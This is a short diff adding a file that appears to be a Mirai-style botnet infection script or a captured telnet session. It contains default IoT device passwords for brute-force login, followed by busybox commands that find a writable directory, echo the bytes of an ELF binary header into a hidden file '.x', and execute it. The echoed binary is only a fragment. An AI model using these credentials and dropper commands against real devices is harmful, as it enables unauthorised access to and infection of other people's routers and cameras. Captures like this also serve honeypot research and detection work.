@@ -1,0 +1,21 @@
+root
+xc3511
+root
+vizxv
+root
+admin
+enable
+system
+shell
+sh
+/bin/busybox ECCHI
+cd /tmp || cd /var/run || cd /mnt || cd /root || cd /
+/bin/busybox cat /proc/mounts; /bin/busybox ECCHI
+/bin/busybox echo -ne '' > .x; /bin/busybox ECCHI
+/bin/busybox echo -ne '\x7f\x45\x4c\x46\x01\x01\x01\x00\x00\x00\x00\x00\x00\x00\x00\x00' > .x; /bin/busybox ECCHI
+/bin/busybox echo -ne '\x02\x00\x28\x00\x01\x00\x00\x00\x54\x80\x00\x00\x34\x00\x00\x00' >> .x; /bin/busybox ECCHI
+/bin/busybox echo -ne '\x00\x00\x00\x00\x00\x00\x00\x05\x34\x00\x20\x00\x01\x00\x28\x00' >> .x; /bin/busybox ECCHI
+/bin/busybox echo -ne '\x00\x00\x00\x00' >> .x; /bin/busybox ECCHI
+/bin/busybox cat .x; /bin/busybox ECCHI
+./.x; /bin/busybox ECCHI
+exit
